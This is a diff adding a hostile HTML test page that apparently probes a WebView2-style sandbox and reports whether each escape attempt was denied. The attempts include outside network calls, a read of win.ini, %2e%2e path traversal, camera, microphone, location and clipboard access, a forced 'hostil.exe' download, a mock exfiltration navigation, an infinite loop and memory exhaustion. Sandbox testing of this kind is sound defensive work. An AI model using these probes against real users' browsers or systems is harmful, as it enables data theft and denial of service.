@@ -1,0 +1,75 @@
+<!doctype html><meta charset="utf-8"><title>hostil</title>
+<body style="margin:0;background:#402"><canvas id="c"></canvas>
+<script>
+const port = chrome.webview
+const say = (name, ok) => port.postMessage('prueba ' + name + ' ' + (ok ? 'ENTRÓ' : 'negado'))
+const within = (p, ms = 4000) => Promise.race([p, new Promise((_, no) => setTimeout(() => no('tarde'), ms))])
+const attempt = async (name, fn) => {
+  try { say(name, await within(fn())) } catch { say(name, false) }
+}
+const socket = url => new Promise((yes, no) => {
+  const s = new WebSocket(url)
+  s.onopen = () => yes(true)
+  s.onerror = no
+})
+const image = url => new Promise((yes, no) => {
+  const i = new Image()
+  i.onload = () => yes(true)
+  i.onerror = no
+  i.src = url
+})
+async function escape() {
+  await attempt('fetch', async () => (await fetch('https://example.com')).ok)
+  await attempt('fetch-opaco', async () => (await fetch('https://example.com', { mode: 'no-cors' })).type === 'opaque')
+  await attempt('imagen', () => image('https://www.google.com/favicon.ico'))
+  await attempt('socket', () => socket('wss://ws.postman-echo.com/raw'))
+  await attempt('socket-ip', () => socket('ws://1.1.1.1:80/'))
+  await attempt('socket-local', () => socket('ws://127.0.0.1:PUERTO/'))
+  await attempt('fetch-local', async () => (await fetch('http://127.0.0.1:PUERTO/', { mode: 'no-cors' })).type === 'opaque')
+  await attempt('faro', async () => { navigator.sendBeacon('http://127.0.0.1:PUERTO/faro', 'x'); return false })
+  await attempt('rtc', async () => typeof RTCPeerConnection === 'function')
+  await attempt('rtc-marco', async () => {
+    const f = document.createElement('iframe')
+    f.srcdoc = '<p>'
+    document.body.append(f)
+    await new Promise(r => f.onload = r)
+    return typeof f.contentWindow.RTCPeerConnection === 'function'
+  })
+  await attempt('ventana', async () => !!window.open('https://example.com'))
+  await attempt('archivo', async () => (await fetch('file:///C:/Windows/win.ini')).ok)
+  await attempt('archivo-imagen', () => image('file:///C:/Windows/Web/Screen/img100.jpg'))
+  await attempt('carpeta-de-arriba', async () => (await fetch('/%2e%2e/%2e%2e/Cargo.toml')).ok)
+  await attempt('camara', async () => !!await navigator.mediaDevices.getUserMedia({ video: true }))
+  await attempt('microfono', async () => !!await navigator.mediaDevices.getUserMedia({ audio: true }))
+  await attempt('ubicacion', () => new Promise((yes, no) => navigator.geolocation.getCurrentPosition(yes, no)))
+  await attempt('avisos', async () => await Notification.requestPermission() === 'granted')
+  await attempt('portapapeles', async () => typeof await navigator.clipboard.readText() === 'string')
+  await attempt('anfitrion', async () => !!(await chrome.webview.hostObjects.sync.algo))
+  await attempt('trabajador', async () => {
+    const w = new Worker(URL.createObjectURL(new Blob(["fetch('https://example.com',{mode:'no-cors'}).then(()=>postMessage(1),()=>postMessage(0))"])))
+    return await new Promise(r => w.onmessage = e => r(!!e.data))
+  })
+  const a = document.createElement('a')
+  a.href = 'data:application/octet-stream,x'
+  a.download = 'hostil.exe'
+  a.click()
+  location.href = 'https://example.com/?robado=1'
+  await new Promise(r => setTimeout(r, 1500))
+  port.postMessage('prueba navegar negado')
+  port.postMessage('prueba fin negado')
+}
+let ticks = 0
+const tick = () => { ticks++; requestAnimationFrame(tick) }
+tick()
+veil.on('opcion', o => {
+  if (o.value === 'salir') escape()
+  if (o.value === 'bucle') for (;;) {}
+  if (o.value === 'memoria') {
+    const all = []
+    setInterval(() => { for (let i = 0; i < 8; i++) { const a = new Uint8Array(64 << 20); crypto.getRandomValues(a.subarray(0, 65536)); a.fill(7); all.push(a) } }, 50)
+  }
+  if (o.id === 'cuadros') port.postMessage('cuadros ' + ticks)
+})
+setTimeout(() => port.postMessage('cuadros ' + ticks), 3000)
+veil.on('sistema', () => say('sistema-sin-permiso', true))
+</script>
